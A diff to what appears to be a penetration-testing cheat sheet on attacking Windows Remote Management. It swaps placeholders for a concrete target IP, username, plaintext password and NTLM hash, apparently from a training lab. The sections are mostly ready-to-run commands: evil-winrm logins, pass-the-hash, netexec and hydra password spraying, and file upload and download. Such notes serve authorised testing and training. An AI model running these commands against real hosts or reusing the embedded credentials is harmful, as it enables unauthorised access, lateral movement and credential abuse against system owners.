@@ -23,11 +23,11 @@ Leverage Windows Remote Management (WinRM) to execute commands remotely. WinRM i
 
 ```bash
 # NetExec (CrackMapExec successor) - Check WinRM Access
-netexec winrm <TARGET_IP> -u <USER> -p <PASSWORD>
-netexec winrm <TARGET_IP> -u <USER> -H <NTLM_HASH>
+netexec winrm 172.16.5.25 -u forend -p Klmcargo2
+netexec winrm 172.16.5.25 -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe
 
 # Nmap Service Detection
-nmap -p 5985,5986 --script http-winrm-info <TARGET_IP>
+nmap -p 5985,5986 --script http-winrm-info 172.16.5.25
 ```
 
 ## Manual
@@ -36,7 +36,7 @@ nmap -p 5985,5986 --script http-winrm-info <TARGET_IP>
 
 ```bash
 # Check if WS-Man endpoint is responsive
-curl http://<TARGET_IP>:5985/wsman
+curl http://172.16.5.25:5985/wsman
 
 # Expected: HTTP 405 Method Not Allowed (Service is up)
 # Expected: HTTP 401 Unauthorized (Auth required)
@@ -91,20 +91,20 @@ curl http://<TARGET_IP>:5985/wsman
 
 ```bash
 # Verify user has WinRM rights
-netexec winrm <TARGET_IP> -u <USER> -p <PASS>
+netexec winrm 172.16.5.25 -u forend -p Klmcargo2
 ```
 
 ### EXPLOIT
 
 ```bash
 # Standard Login
-evil-winrm -i <TARGET_IP> -u <USER> -p <PASSWORD>
+evil-winrm -i 172.16.5.25 -u forend -p Klmcargo2
 
 # Pass-the-Hash (No password needed)
-evil-winrm -i <TARGET_IP> -u <USER> -H <NTLM_HASH>
+evil-winrm -i 172.16.5.25 -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe
 
 # Load Custom Scripts Directory
-evil-winrm -i <TARGET_IP> -u <USER> -p <PASS> -s /path/to/local/scripts/
+evil-winrm -i 172.16.5.25 -u forend -p Klmcargo2 -s /path/to/local/scripts/
 ```
 
 ### VERIFY
@@ -149,10 +149,10 @@ Invoke-BloodHound -CollectionMethod All
 
 ```bash
 # NetExec Spraying
-netexec winrm <TARGET_IP> -u users.txt -p passwords.txt --continue-on-success
+netexec winrm 172.16.5.25 -u users.txt -p passwords.txt --continue-on-success
 
 # Hydra (Less reliable for WinRM)
-hydra -L users.txt -p 'Password123!' winrm://<TARGET_IP>
+hydra -L users.txt -p 'Password123!' winrm://172.16.5.25
 ```
 
 ---
@@ -207,13 +207,13 @@ WINRM ATTACKS
 
 |Goal|Command|
 |---|---|
-|Check Access|`curl http://<IP>:5985/wsman`|
-|Connect|`evil-winrm -i <IP> -u <USER> -p <PASS>`|
-|Pass-the-Hash|`evil-winrm -i <IP> -u <USER> -H <HASH>`|
+|Check Access|`curl http://172.16.5.25:5985/wsman`|
+|Connect|`evil-winrm -i 172.16.5.25 -u forend -p Klmcargo2`|
+|Pass-the-Hash|`evil-winrm -i 172.16.5.25 -u forend -H <HASH>`|
 |Upload File|`upload local.txt remote.txt`|
 |Download File|`download remote.txt local.txt`|
 |Load Scripts|`evil-winrm ... -s /local/scripts/`|
-|NetExec Check|`netexec winrm <IP> -u u -p p`|
+|NetExec Check|`netexec winrm 172.16.5.25 -u u -p p`|
 
 ---
 
